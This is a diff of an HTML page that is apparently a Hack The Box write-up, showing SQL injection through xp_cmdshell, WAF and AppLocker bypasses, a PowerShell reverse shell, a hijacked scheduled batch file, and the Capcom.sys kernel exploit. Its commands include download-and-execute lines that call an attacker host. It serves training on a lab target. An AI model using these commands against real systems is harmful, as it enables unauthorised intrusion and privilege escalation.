   -o /dev/null -w "%{http_code}\n"
 # Returns: 302
 </code></pre>
 <p><strong>Test 3: Invalid input (no SQL)</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 10"><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 10"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
   -d "username=admin&amp;password=REDACTED&amp;logintype=abc&amp;rememberme=ON&amp;B1=LogIn" \
   -o /dev/null -w "%{http_code}\n"
 # Returns: 500 (Internal Server Error)
 </code></pre>
 
-<p><strong>Error messages are information.</strong> The <code>500</code> error when <code>logintype=abc</code> tells us the application expects a number and crashes when it gets text. But when we send <code>1--+-x</code> (a number followed by a SQL comment), it returns <code>302</code>- the same as a successful login.</p>
+<p><strong>Error messages are information.</strong> The <code class="article-code-short">500</code> error when <code>logintype=abc</code> tells us the application expects a number and crashes when it gets text. But when we send <code class="article-code-short">1--+-x</code> (a number followed by a SQL comment), it returns <code class="article-code-short">302</code>- the same as a successful login.</p>
 <p>This means the SQL query looks something like:</p>
-<pre tabindex="0" aria-label="sql code or terminal block 11"><code class="language-sql" data-language="sql">SELECT * FROM users WHERE username='admin' AND password='REDACTED' AND logintype=2
+<pre data-code-bar role="group" tabindex="0" aria-label="sql code, block 11"><span class="article-code-toolbar" data-language="sql"></span><code class="language-sql" data-language="sql">SELECT * FROM users WHERE username='admin' AND password='REDACTED' AND logintype=2
 </code></pre>
-<p>When we send <code>1--+-x</code>, it becomes:</p>
-<pre tabindex="0" aria-label="sql code or terminal block 12"><code class="language-sql" data-language="sql">SELECT * FROM users WHERE username='admin' AND password='REDACTED' AND logintype=1--+-x
+<p>When we send <code class="article-code-short">1--+-x</code>, it becomes:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="sql code, block 12"><span class="article-code-toolbar" data-language="sql"></span><code class="language-sql" data-language="sql">SELECT * FROM users WHERE username='admin' AND password='REDACTED' AND logintype=1--+-x
 </code></pre>
-<p>The <code>--</code> comments out the rest of the query, and the <code>1</code> makes the <code>WHERE</code> clause true (assuming the user exists). The <code>302</code> redirect means the query returned rows -<strong>we have SQL injection</strong>.</p>
-<p><strong>Why <code>logintype</code> and not <code>username</code>?</strong> Because <code>username</code> and <code>password</code> are likely wrapped in quotes in the SQL query, so our input is treated as a string. But <code>logintype</code> is used as a raw number, so we can inject SQL operators directly.</p>
+<p>The <code class="article-code-short">--</code> comments out the rest of the query, and the <code class="article-code-short">1</code> makes the <code class="article-code-short">WHERE</code> clause true (assuming the user exists). The <code class="article-code-short">302</code> redirect means the query returned rows -<strong>we have SQL injection</strong>.</p>
+<p><strong>Why <code>logintype</code> and not <code class="article-code-short">username</code>?</strong> Because <code class="article-code-short">username</code> and <code class="article-code-short">password</code> are likely wrapped in quotes in the SQL query, so our input is treated as a string. But <code>logintype</code> is used as a raw number, so we can inject SQL operators directly.</p>
 <hr>
 <h2 id="step-5-exploiting-sql-injection-with-stacked-queries">Step 5: Exploiting SQL Injection with Stacked Queries</h2>
 
-<p>We confirm we can execute arbitrary SQL commands using <strong>stacked queries</strong> (multiple queries separated by <code>;</code>).</p>
+<p>We confirm we can execute arbitrary SQL commands using <strong>stacked queries</strong> (multiple queries separated by <code class="article-code-short">;</code>).</p>
 
-<p>Classic ASP with MSSQL is notorious for allowing stacked queries by default. This means if we can inject <code>;</code>, we can run entirely new SQL commands - including system commands via <code>xp_cmdshell</code>.</p>
+<p>Classic ASP with MSSQL is notorious for allowing stacked queries by default. This means if we can inject <code class="article-code-short">;</code>, we can run entirely new SQL commands - including system commands via <code>xp_cmdshell</code>.</p>
 <h3 id="understanding-stacked-queries">Understanding Stacked Queries</h3>
 <p>In MySQL, stacked queries are often disabled. But in <strong>Microsoft SQL Server with ASP/ADO</strong>, they're frequently enabled. This is a critical distinction. A stacked query attack looks like:</p>
-<pre tabindex="0" aria-label="sql code or terminal block 13"><code class="language-sql" data-language="sql">SELECT * FROM users WHERE logintype=3; EXEC xp_cmdshell 'whoami'; -- -
+<pre data-code-bar role="group" tabindex="0" aria-label="sql code, block 13"><span class="article-code-toolbar" data-language="sql"></span><code class="language-sql" data-language="sql">SELECT * FROM users WHERE logintype=3; EXEC xp_cmdshell 'whoami'; -- -
 </code></pre>
 <p>The database executes:</p>
 <ol>
-<li>The original <code>SELECT</code></li>
+<li>The original <code class="article-code-short">SELECT</code></li>
 <li>Our injected <code>EXEC xp_cmdshell 'whoami'</code></li>
 </ol>
 <h3 id="confirming-stacked-queries-work">Confirming Stacked Queries Work</h3>
-<p>We can't easily see the output (blind injection), so we use a <strong>time-based or network-based</strong> confirmation. The classic approach is <code>ping</code>- if we see ICMP packets, our command executed.</p>
+<p>We can't easily see the output (blind injection), so we use a <strong>time-based or network-based</strong> confirmation. The classic approach is <code class="article-code-short">ping</code>- if we see ICMP packets, our command executed.</p>
 <p><strong>Start tcpdump to watch for pings:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 14"><code class="language-bash" data-language="bash">sudo tcpdump -ni tun0 icmp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 14"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo tcpdump -ni tun0 icmp
 </code></pre>
 <p><strong>Send the stacked query:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 15"><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 15"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
   --data-urlencode "username=admin" \
   --data-urlencode "password=REDACTED" \
   --data-urlencode "logintype=3;EXEC xp_cmDshElL 'ping 10.10.16.84'-- -" \
   -d "rememberme=ON&amp;B1=LogIn" \
   -o /dev/null -w "%{http_code}\n"
 </code></pre>
-<p><strong>Result:</strong> <code>302</code> HTTP code, and <code>tcpdump</code> shows ICMP echo requests from <code>10.129.228.121</code>.</p>
+<p><strong>Result:</strong> <code class="article-code-short">302</code> HTTP code, and <code class="article-code-short">tcpdump</code> shows ICMP echo requests from <code>10.129.228.121</code>.</p>
 
 <p><strong>Blind injection doesn't mean helpless.</strong> Even though we don't see command output in the HTTP response, we can confirm execution through side effects:</p>
 <ul>
@@ -212,7 +212,7 @@ username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=Lo
 <li><strong>Time delays:</strong> <code>WAITFOR DELAY '0:0:5'</code> makes the response take 5 seconds</li>
 <li><strong>File system:</strong> Write files we can read later</li>
 </ul>
-<p>The <code>ping</code> is our "canary" - it proves we have arbitrary command execution.</p>
+<p>The <code class="article-code-short">ping</code> is our "canary" - it proves we have arbitrary command execution.</p>
 <hr>
 <h2 id="step-6-waf-bypass-and-xp-cmdshell">Step 6: WAF Bypass &amp; xp_cmdshell</h2>
 
@@ -229,15 +229,15 @@ username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=Lo
 </thead>
 <tbody><tr>
 <td><code>3;EXEC xp_cmdshell 'ping ...'</code></td>
-<td><code>500</code> Error</td>
+<td><code class="article-code-short">500</code> Error</td>
 </tr>
 <tr>
 <td><code>3;EXEC xp_cmdshell "ping ..."</code></td>
-<td><code>302</code> Instantly, no ping</td>
+<td><code class="article-code-short">302</code> instantly, no ping</td>
 </tr>
 <tr>
 <td><code>3;EXEC xp_cmDshElL "ping ..."</code></td>
-<td><code>302</code> After 5 seconds, ping received!</td>
+<td><code class="article-code-short">302</code> after 5 seconds, ping received!</td>
 </tr>
 </tbody></table>
 
@@ -245,7 +245,7 @@ username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=Lo
 <p>Test variations:</p>
 <ul>
 <li>Uppercase/lowercase/mixed case</li>
-<li>URL encoding (<code>%20</code> instead of space)</li>
+<li>URL encoding (<code class="article-code-short">%20</code> instead of space)</li>
 <li>Double encoding</li>
 <li>Unicode normalization</li>
 <li>Comment insertion (<code>xp_/*foo*/cmdshell</code>)</li>
@@ -258,15 +258,15 @@ username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=Lo
 <p>PowerShell is deeply integrated into Windows and can easily create network connections, download files, and execute complex scripts. It's the ideal payload delivery mechanism on Windows targets.</p>
 <h3 id="the-first-obstacle-applocker">The First Obstacle: AppLocker</h3>
 <p>We try to run PowerShell:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 16"><code class="language-powershell" data-language="powershell">powershell.exe -c "ping 10.10.16.84"
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 16"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">powershell.exe -c "ping 10.10.16.84"
 </code></pre>
 <p>Nothing happens.</p>
 <p>We try the full path:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 17"><code class="language-powershell" data-language="powershell">C:\Windows\system32\windowspowershell\v1.0\powershell.exe -c "ping 10.10.16.84"
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 17"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">C:\Windows\system32\windowspowershell\v1.0\powershell.exe -c "ping 10.10.16.84"
 </code></pre>
 <p>Still nothing.</p>
 <p>But the 32-bit version:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 18"><code class="language-powershell" data-language="powershell">C:\Windows\SysWow64\WindowsPowerShell\v1.0\powershell.exe -c "ping 10.10.16.84"
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 18"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">C:\Windows\SysWow64\WindowsPowerShell\v1.0\powershell.exe -c "ping 10.10.16.84"
 </code></pre>
 <p><strong>It works!</strong></p>
 <h3 id="understanding-applocker">Understanding AppLocker</h3>
@@ -277,35 +277,35 @@ username=admin&amp;password=REDACTED&amp;logintype=2&amp;rememberme=ON&amp;B1=Lo
 </ul>
 <p>However, administrators often forget about:</p>
 <ul>
-<li><strong>32-bit versions</strong> of programs in <code>SysWow64</code></li>
+<li><strong>32-bit versions</strong> of programs in <code class="article-code-short">SysWow64</code></li>
 <li><strong>Trusted directories</strong> like <code>C:\Windows\System32\spool\drivers\color</code></li>
 <li><strong>Built-in binaries</strong> like <code>msbuild.exe</code> that can execute code</li>
 </ul>
 <p>This is a <strong>classic sysadmin mistake</strong>: blocking the obvious path but leaving alternate paths wide open.</p>
 <h3 id="the-second-obstacle-windows-firewall">The Second Obstacle: Windows Firewall</h3>
 <p>We check the firewall rules:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 19"><code class="language-powershell" data-language="powershell">Get-NetFirewallProfile
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 19"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">Get-NetFirewallProfile
 Get-NetFirewallRule -Direction Outbound -Enabled True
 </code></pre>
 <p><strong>All profiles block outbound by default.</strong> Only ports <strong>80</strong> and <strong>443</strong> are allowed out.</p>
 <p>This means our reverse shell <strong>must</strong> connect back on port 443 (or 80). Using any other port will fail silently.</p>
 <h3 id="the-reverse-shell-setup">The Reverse Shell Setup</h3>
 <p><strong>On Kali:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 20"><code class="language-bash" data-language="bash"># Terminal 1: HTTP server to serve payload
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 20"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Terminal 1: HTTP server to serve payload
 cd /tmp &amp;&amp; sudo python3 -m http.server 80
 
 # Terminal 2: Reverse shell listener
 rlwrap -cAr nc -lvnp 443
 </code></pre>
 <p><strong>Download the Nishang PowerShell reverse shell:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 21"><code class="language-bash" data-language="bash">wget https://raw.githubusercontent.com/samratashok/nishang/master/Shells/Invoke-PowerShellTcp.ps1 -O REV.PS1
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 21"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">wget https://raw.githubusercontent.com/samratashok/nishang/master/Shells/Invoke-PowerShellTcp.ps1 -O REV.PS1
 echo 'Invoke-PowerShellTcp -Reverse -IPAddress 10.10.16.84 -Port 443' &gt;&gt; REV.PS1
 </code></pre>
 <blockquote>
-<p><strong>Why <code>REV.PS1</code> in uppercase?</strong> MSSQL's <code>xp_cmdshell</code> upper-cases the command string before execution. When PowerShell requests <code>rev.ps1</code>, it actually requests <code>REV.PS1</code>. Python's HTTP server is case-sensitive on Linux, so we name the file <code>REV.PS1</code> to match.</p>
+<p><strong>Why <code class="article-code-short">REV.PS1</code> in uppercase?</strong> MSSQL's <code>xp_cmdshell</code> upper-cases the command string before execution. When PowerShell requests <code class="article-code-short">rev.ps1</code>, it actually requests <code class="article-code-short">REV.PS1</code>. Python's HTTP server is case-sensitive on Linux, so we name the file <code class="article-code-short">REV.PS1</code> to match.</p>
 </blockquote>
 <p><strong>Trigger the shell via SQL injection:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X POST "http://members.streetfighterclub.htb/old/verify.asp" \
   --data-urlencode "username=admin" \
   --data-urlencode "password=REDACTED" \
   --data-urlencode "logintype=3;EXEC xp_cmDshElL 'C:\Windows\SysWow64\WindowsPowerShell\v1.0\powershell.exe \"iex(new-object net.webclient).downloadstring(\\\"http://10.10.16.84/REV.PS1\\\")\"'-- -" \
@@ -313,7 +313,7 @@ echo 'Invoke-PowerShellTcp -Reverse -IPAddress 10.10.16.84 -Port 443' &gt;&gt; R
   -o /dev/null -w "%{http_code}\n"
 </code></pre>
 <p><strong>Result:</strong> We catch a shell:</p>
-<pre tabindex="0" aria-label="Code or terminal block 23"><code>Windows PowerShell running as user sqlserv on FIGHTER
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 23"><span class="article-code-toolbar" data-language="text"></span><code>Windows PowerShell running as user sqlserv on FIGHTER
 PS C:\Windows\system32&gt; whoami
 fighter\sqlserv
 </code></pre>
@@ -329,84 +329,84 @@ fighter\sqlserv
 <hr>
 <h2 id="step-8-privilege-escalation-to-decoder">Step 8: Privilege Escalation to decoder</h2>
 
-<p>We enumerate the system as <code>sqlserv</code> and find a way to escalate to the <code>decoder</code> user.</p>
+<p>We enumerate the system as <code class="article-code-short">sqlserv</code> and find a way to escalate to the <code class="article-code-short">decoder</code> user.</p>
 <h3 id="system-enumeration">System Enumeration</h3>
 <p><strong>Users on the box:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 24"><code class="language-powershell" data-language="powershell">net user
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 24"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">net user
 # Output: Administrator, decoder, Guest, sqlserv
 </code></pre>
 <p><strong>Interesting file:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 25"><code class="language-powershell" data-language="powershell"># C:\users\decoder\clean.bat
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 25"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell"># C:\users\decoder\clean.bat
 @echo off
 del /q /s c:\users\decoder\appdata\local\TEMP\*.tmp
 exit
 </code></pre>
 <p>This looks like a <strong>scheduled task</strong>- a script that runs periodically to clean up temp files.</p>
 <p><strong>Permissions on clean.bat:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 26"><code class="language-powershell" data-language="powershell">icacls clean.bat
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 26"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">icacls clean.bat
 # Output: clean.bat Everyone:(M)
 </code></pre>
 <p><code>Everyone:(M)</code> means <strong>any user can modify this file</strong>.</p>
 <h3 id="the-plan">The Plan</h3>
-<p>If we can modify <code>clean.bat</code> to run our code instead of (or in addition to) cleaning temp files, the scheduled task will execute it as <code>decoder</code>.</p>
+<p>If we can modify <code>clean.bat</code> to run our code instead of (or in addition to) cleaning temp files, the scheduled task will execute it as <code class="article-code-short">decoder</code>.</p>
 <h3 id="the-obstacles">The Obstacles</h3>
 <ol>
-<li><p><strong>AppLocker blocks writing <code>.bat</code> files:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 27"><code class="language-powershell" data-language="powershell">echo "test" &gt; clean.bat
+<li><p><strong>AppLocker blocks writing <code class="article-code-short">.bat</code> files:</strong></p>
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 27"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">echo "test" &gt; clean.bat
 # Access denied
 </code></pre>
 </li>
-<li><p><strong>The file has an <code>exit</code> command:</strong> Even if we append to the file, nothing after <code>exit</code> will run.</p>
+<li><p><strong>The file has an <code class="article-code-short">exit</code> command:</strong> Even if we append to the file, nothing after <code class="article-code-short">exit</code> will run.</p>
 </li>
 </ol>
 <h3 id="the-solution-truncate-and-append">The Solution: Truncate and Append</h3>
 <p><strong>Truncate the file using <code>copy /y NUL</code>:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 28"><code class="language-powershell" data-language="powershell">cmd /c "copy /y NUL clean.bat"
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 28"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">cmd /c "copy /y NUL clean.bat"
 </code></pre>
 <p>Surprisingly, this works! <code>copy NUL file</code> creates an empty file using the <strong>append</strong> permission, which <code>Everyone:(M)</code> grants us.</p>
 <p><strong>Plant our payload:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 29"><code class="language-powershell" data-language="powershell">cmd /c "echo powershell iex(new-object net.webclient).downloadstring('http://10.10.16.84/REV.PS1') &gt;&gt; clean.bat"
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 29"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">cmd /c "echo powershell iex(new-object net.webclient).downloadstring('http://10.10.16.84/REV.PS1') &gt;&gt; clean.bat"
 </code></pre>
 <p>Now <code>clean.bat</code> contains only our reverse shell command.</p>
 <h3 id="waiting-for-the-scheduled-task">Waiting for the Scheduled Task</h3>
 <p>Scheduled tasks that run every minute are common for cleanup scripts. We wait up to 60 seconds for the task to trigger.</p>
-<p><strong>Result:</strong> A new connection on our <code>nc</code> listener:</p>
-<pre tabindex="0" aria-label="Code or terminal block 30"><code>Windows PowerShell running as user decoder on FIGHTER
+<p><strong>Result:</strong> A new connection on our <code class="article-code-short">nc</code> listener:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 30"><span class="article-code-toolbar" data-language="text"></span><code>Windows PowerShell running as user decoder on FIGHTER
 PS C:\Windows\system32&gt; whoami
 fighter\decoder
 </code></pre>
 
-<p><strong>File permissions are common checks.</strong> In Windows, <code>icacls</code> is your best friend. Check:</p>
+<p><strong>File permissions are common checks.</strong> In Windows, <code class="article-code-short">icacls</code> is your best friend. Check:</p>
 <ul>
 <li>Who owns files in user directories?</li>
 <li>What permissions do service accounts have on scripts?</li>
-<li>Are there <code>.bat</code>, <code>.ps1</code>, <code>.vbs</code> files that run automatically?</li>
+<li>Are there <code class="article-code-short">.bat</code>, <code class="article-code-short">.ps1</code>, <code class="article-code-short">.vbs</code> files that run automatically?</li>
 </ul>
-<p>The <code>copy /y NUL</code> trick is a classic <strong>AppLocker bypass</strong> for file truncation. When you can't overwrite a file directly (blocked by extension), truncating via <code>copy</code> uses different Windows APIs that may not be restricted.</p>
+<p>The <code>copy /y NUL</code> trick is a classic <strong>AppLocker bypass</strong> for file truncation. When you can't overwrite a file directly (blocked by extension), truncating via <code class="article-code-short">copy</code> uses different Windows APIs that may not be restricted.</p>
 <hr>
 <h2 id="step-9-getting-the-user-flag">Step 9: Getting the User Flag</h2>
 
-<pre tabindex="0" aria-label="powershell code or terminal block 31"><code class="language-powershell" data-language="powershell">type C:\Users\decoder\desktop\user.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 31"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">type C:\Users\decoder\desktop\user.txt
 </code></pre>
 <h3 id="the-flag">The Flag</h3>
-<pre tabindex="0" aria-label="Code or terminal block 32"><code>bb6163[redacted]5934297
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 32"><span class="article-code-toolbar" data-language="text"></span><code>bb6163[redacted]5934297
 </code></pre>
 
 <p><strong>Check what you've compromised.</strong> After escalating to a new user, immediately check their desktop, documents, and browser history. The user flag is often just sitting there, but sometimes you'll find credentials, SSH keys, or other useful files.</p>
 <hr>
 <h2 id="step-10-privilege-escalation-to-system">Step 10: Privilege Escalation to SYSTEM</h2>
 
-<p>We discover a vulnerable kernel driver (<code>capcom.sys</code>) and exploit it to gain <code>SYSTEM</code> privileges.</p>
+<p>We discover a vulnerable kernel driver (<code>capcom.sys</code>) and exploit it to gain <code class="article-code-short">SYSTEM</code> privileges.</p>
 <h3 id="discovery">Discovery</h3>
 <p><strong>Check loaded drivers:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 33"><code class="language-powershell" data-language="powershell">driverquery /v | findstr /iv "system32\\drivers"
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 33"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">driverquery /v | findstr /iv "system32\\drivers"
 </code></pre>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 34"><code>Capcom       Capcom                 Capcom                 Kernel        Auto       Running    OK         TRUE        FALSE        0                 1.280       0          05/09/2016 08:43:33    \??\C:\Windows\drivers\Capcom.sys                384
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 34"><span class="article-code-toolbar" data-language="text"></span><code>Capcom       Capcom                 Capcom                 Kernel        Auto       Running    OK         TRUE        FALSE        0                 1.280       0          05/09/2016 08:43:33    \??\C:\Windows\drivers\Capcom.sys                384
 </code></pre>
 <p><strong>Why is this suspicious?</strong></p>
 <ul>
-<li><code>Capcom</code> is a video game company (makes Street Fighter!)</li>
+<li><code class="article-code-short">Capcom</code> is a video game company (makes Street Fighter!)</li>
 <li>The driver is in <code>C:\Windows\</code> instead of <code>C:\Windows\System32\drivers</code></li>
 <li>It's a <strong>third-party kernel driver</strong> on a server - unusual</li>
 </ul>
@@ -417,56 +417,56 @@ fighter\decoder
 <li>The driver exposes an IOCTL that disables SMEP (Supervisor Mode Execution Prevention)</li>
 <li>It then executes a user-provided function pointer</li>
 <li>Attackers can pass a pointer to their shellcode</li>
-<li>The shellcode runs in kernel mode with <code>SYSTEM</code> privileges</li>
+<li>The shellcode runs in kernel mode with <code class="article-code-short">SYSTEM</code> privileges</li>
 </ol>
 <h3 id="the-exploit">The Exploit</h3>
 <p>We use the <strong>Capcom-Rootkit</strong> PowerShell exploit by FuzzySecurity:</p>
 <p><strong>On Kali:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 35"><code class="language-bash" data-language="bash">cd /tmp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 35"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cd /tmp
 git clone https://github.com/FuzzySecurity/Capcom-Rootkit.git
 cd Capcom-Rootkit
 find . -name "*.ps1" -exec cat {} \; -exec echo \; &gt; /tmp/capcom-all
 </code></pre>
 <p><strong>On Target (as decoder):</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 36"><code class="language-powershell" data-language="powershell"># Load all the PowerShell functions into our session
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 36"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell"># Load all the PowerShell functions into our session
 iex(new-object net.webclient).downloadstring('http://10.10.16.84/capcom-all')
 
 # Execute the exploit
 capcom-elevatepid
 </code></pre>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 37"><code>[+] SYSTEM Token: 0xFFFFC00119E077CA
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 37"><span class="article-code-toolbar" data-language="text"></span><code>[+] SYSTEM Token: 0xFFFFC00119E077CA
 [+] Found PID: 2044
 [+] PID token: 0xFFFFC0011B9A8067
 [!] Duplicating SYSTEM token!
 </code></pre>
 <p><strong>Verify:</strong></p>
-<pre tabindex="0" aria-label="powershell code or terminal block 38"><code class="language-powershell" data-language="powershell">whoami
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 38"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">whoami
 # nt authority\system
 </code></pre>
 
 <p><strong>Kernel drivers are high-impact attack surfaces.</strong> Any third-party kernel driver is a potential privilege escalation vector. Here's how to find them:</p>
 <ol>
-<li><code>driverquery /v</code> : list all drivers</li>
+<li><code>driverquery /v</code>: list all drivers</li>
 <li>Look for non-Microsoft drivers</li>
 <li>Look for drivers in unusual paths</li>
 <li>Google the driver name + "exploit" or "vulnerability"</li>
 </ol>
 <p>The Capcom driver is <strong>famous</strong> in the security community. When you see it, you know it's exploitable. Building a mental database of known-vulnerable drivers (Capcom, DBUtil, RTCore64, etc.) is essential for Windows privilege escalation.</p>
-<p><strong>Why PowerShell?</strong> Because AppLocker blocks <code>.exe</code> files, but we're running PowerShell code directly in memory. No file is written to disk, so AppLocker never sees it.</p>
+<p><strong>Why PowerShell?</strong> Because AppLocker blocks <code class="article-code-short">.exe</code> files, but we're running PowerShell code directly in memory. No file is written to disk, so AppLocker never sees it.</p>
 <hr>
 <h2 id="step-11-getting-the-root-flag">Step 11: Getting the Root Flag</h2>
 <h3 id="what-we-find">What We Find</h3>
-<pre tabindex="0" aria-label="powershell code or terminal block 39"><code class="language-powershell" data-language="powershell">cd C:\users\administrator\desktop
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 39"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">cd C:\users\administrator\desktop
 ls
 </code></pre>
 <p>Output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 40"><code>checkdll.dll
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 40"><span class="article-code-toolbar" data-language="text"></span><code>checkdll.dll
 root.exe
 </code></pre>
-<p>No <code>root.txt</code>! The flag is hidden behind a reverse-engineering challenge.</p>
+<p>No <code class="article-code-short">root.txt</code>! The flag is hidden behind a reverse-engineering challenge.</p>
 <h3 id="analyzing-root-exe">Analyzing root.exe</h3>
-<pre tabindex="0" aria-label="powershell code or terminal block 41"><code class="language-powershell" data-language="powershell">.\root.exe
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 41"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">.\root.exe
 # Output: C:\users\administrator\desktop\root.exe &lt;password&gt;
 
 .\root.exe wrongpassword
@@ -476,44 +476,44 @@ root.exe
 <ol>
 <li>Takes a password argument</li>
 <li>Calls <code>check(password)</code> from <code>checkdll.dll</code></li>
-<li>If <code>check</code> returns <code>1</code>, prints the flag</li>
-<li>If <code>check</code> returns <code>0</code>, prints an error</li>
+<li>If <code class="article-code-short">check</code> returns <code class="article-code-short">1</code>, prints the flag</li>
+<li>If <code class="article-code-short">check</code> returns <code class="article-code-short">0</code>, prints an error</li>
 </ol>
 <h3 id="reverse-engineering-checkdll-dll">Reverse Engineering checkdll.dll</h3>
 <p>We can copy the files to our web root and download them to Kali for analysis:</p>
-<pre tabindex="0" aria-label="powershell code or terminal block 42"><code class="language-powershell" data-language="powershell">copy checkdll.dll C:\inetpub\wwwroot\street\checkdll.dll
+<pre data-code-bar role="group" tabindex="0" aria-label="powershell code, block 42"><span class="article-code-toolbar" data-language="powershell"></span><code class="language-powershell" data-language="powershell">copy checkdll.dll C:\inetpub\wwwroot\street\checkdll.dll
 copy root.exe C:\inetpub\wwwroot\street\root.exe
 </code></pre>
 <p><strong>On Kali:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 43"><code class="language-bash" data-language="bash">wget http://members.streetfighterclub.htb/street/checkdll.dll
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 43"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">wget http://members.streetfighterclub.htb/street/checkdll.dll
 wget http://members.streetfighterclub.htb/street/root.exe
 </code></pre>
 <p><strong>Analyzing with Python instead of Ghidra:</strong></p>
-<p>The <code>check</code> function in <code>checkdll.dll</code>:</p>
+<p>The <code class="article-code-short">check</code> function in <code>checkdll.dll</code>:</p>
 <ol>
 <li>Takes a 10-character password</li>
-<li>XORs each byte with <code>9</code></li>
+<li>XORs each byte with <code class="article-code-short">9</code></li>
 <li>Compares against an obfuscated buffer</li>
 </ol>
-<pre tabindex="0" aria-label="python code or terminal block 44"><code class="language-python" data-language="python">obpass = b'\x46\x6d\x60\x66\x45\x68\x4f\x6c\x7d\x68'
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 44"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">obpass = b'\x46\x6d\x60\x66\x45\x68\x4f\x6c\x7d\x68'
